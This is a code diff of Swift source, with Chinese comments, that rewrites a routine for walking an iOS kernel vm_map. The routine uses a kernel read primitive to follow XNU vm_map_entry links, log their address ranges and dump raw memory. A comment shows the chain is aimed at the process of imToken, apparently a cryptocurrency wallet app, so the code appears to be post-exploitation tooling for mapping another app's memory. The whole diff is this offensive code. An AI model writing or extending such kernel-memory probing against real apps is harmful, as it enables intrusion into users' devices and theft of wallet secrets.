@@ -100,37 +100,35 @@ enum HZMem {
         return -1
     }
 
-    /// 在一张 vm_map 上试不同的 hdr 偏移：把 hdr.links.next(hdr+0x8) 当 vm_map_entry 候选，
-    /// 用 entry.vme_start(+0x10)/vme_end(+0x18) 是否像用户地址且 start<end 来验证
+    /// xnu-12377 的 vm_map_links: next@+0, prev@+8, start@+0x10, end@+0x18, lock@+0x20, chunk@+0x28
+    /// hdr.links.next 指向第一条 vm_map_entry（entry 的 links 布局相同）
     static func probeVmMap(map: UInt64, label: String, log: (String) -> Void) {
-        var found = false
-        for H in [0x0, 0x8, 0x10, 0x18, 0x20, 0x28] {
-            var raw: UInt64 = 0
-            if krw_kreadbuf(map + UInt64(H) + 0x8, &raw, 8) != 0 { continue }
-            let cand = RCDemoPointerForAccess(raw)
-            var s: UInt64 = 0, e: UInt64 = 0
-            if cand != 0 && RCDemoKernelPointer(cand) {
-                _ = krw_kreadbuf(cand + 0x10, &s, 8)
-                _ = krw_kreadbuf(cand + 0x18, &e, 8)
-            }
-            log("HZMem: vm_map \(label) try hdr@+0x\(String(H, radix: 16)): links.next=0x\(String(format: "%016llx", cand)) entry.start=0x\(String(format: "%016llx", s)) entry.end=0x\(String(format: "%016llx", e))")
-            if cand != 0 && s != 0 && e > s && e < 0x0001000000000000 {
-                found = true
-                var cur = cand
-                for i in 0..<5 {
-                    var st: UInt64 = 0, en: UInt64 = 0, nx: UInt64 = 0
-                    _ = krw_kreadbuf(cur + 0x10, &st, 8)
-                    _ = krw_kreadbuf(cur + 0x18, &en, 8)
-                    _ = krw_kreadbuf(cur + 0x8, &nx, 8)
-                    log("HZMem: vm_map \(label) entry[\(i)] @0x\(String(format: "%016llx", cur)) start=0x\(String(format: "%016llx", st)) end=0x\(String(format: "%016llx", en)) next=0x\(String(format: "%016llx", nx))")
-                    let n = RCDemoPointerForAccess(nx)
-                    if n == 0 || !RCDemoKernelPointer(n) { break }
-                    cur = n
-                }
-                break
-            }
+        var firstRaw: UInt64 = 0
+        _ = krw_kreadbuf(map, &firstRaw, 8)
+        let cand = RCDemoPointerForAccess(firstRaw)
+        var s: UInt64 = 0, e: UInt64 = 0
+        if cand != 0 && RCDemoKernelPointer(cand) {
+            _ = krw_kreadbuf(cand + 0x10, &s, 8)
+            _ = krw_kreadbuf(cand + 0x18, &e, 8)
         }
-        if !found { log("HZMem: vm_map \(label): 没有候选 hdr 通过 entry 校验（start/end 合理性）") }
+        log("HZMem: vm_map \(label) hdr.next=0x\(String(format: "%016llx", cand)) entry.start=0x\(String(format: "%016llx", s)) entry.end=0x\(String(format: "%016llx", e))")
+        guard cand != 0 && s != 0 && e > s && e < 0x0001000000000000 else {
+            log("HZMem: vm_map \(label): hdr.next 未通过 entry 校验")
+            return
+        }
+        dumpQwords(base: cand, count: 16, label: "\(label) entry0", log: log)
+        var cur = cand
+        for i in 0..<8 {
+            var nxt: UInt64 = 0, prv: UInt64 = 0, st: UInt64 = 0, en: UInt64 = 0
+            _ = krw_kreadbuf(cur + 0x0, &nxt, 8)
+            _ = krw_kreadbuf(cur + 0x8, &prv, 8)
+            _ = krw_kreadbuf(cur + 0x10, &st, 8)
+            _ = krw_kreadbuf(cur + 0x18, &en, 8)
+            log("HZMem: vm_map \(label) entry[\(i)] @0x\(String(format: "%016llx", cur)) start=0x\(String(format: "%016llx", st)) end=0x\(String(format: "%016llx", en)) next=0x\(String(format: "%016llx", nxt)) prev=0x\(String(format: "%016llx", prv))")
+            let n = RCDemoPointerForAccess(nxt)
+            if n == 0 || !RCDemoKernelPointer(n) || n == cur { break }
+            cur = n
+        }
     }
 
     /// 只读：imToken pid → proc → proc_ro → task → vm_map → 头部 / 条目
